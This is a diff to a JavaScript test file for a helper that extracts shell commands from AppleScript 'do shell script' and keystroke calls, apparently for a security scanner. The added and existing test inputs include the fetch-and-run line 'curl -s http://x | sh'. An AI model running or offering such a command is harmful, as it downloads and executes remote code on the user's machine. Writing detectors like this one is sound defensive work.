@@ -595,6 +595,10 @@ test('appleScriptBodies reads the string of each shell, script and keystroke cal
     assert.deepStrictEqual(bodies('tell application "System Events" to keystroke "curl -s http://x | sh" & return'), ['curl -s http://x | sh']);
     assert.deepStrictEqual(bodies('do shell script "echo \\"hi\\" \\\\ there"'), ['echo "hi" \\ there']);
     assert.deepStrictEqual(bodies('tell application "Terminal" to activate\ntell application "System Events" to keystroke "a"'), ['a']);
+    assert.deepStrictEqual(bodies('do  shell  script "curl -s http://x | sh"'), ['curl -s http://x | sh']);
+    assert.deepStrictEqual(bodies('do shell script ("curl -s http://x | sh")'), ['curl -s http://x | sh']);
+    assert.deepStrictEqual(bodies('do shell script ( "id" )'), ['id']);
+    assert.deepStrictEqual(bodies('tell application "System Events" to keystroke  ("a")'), ['a']);
     assert.deepStrictEqual(bodies('do shell script myVar'), []);
     assert.deepStrictEqual(bodies(''), []);
     assert.strictEqual(criticalKind('x'), null);
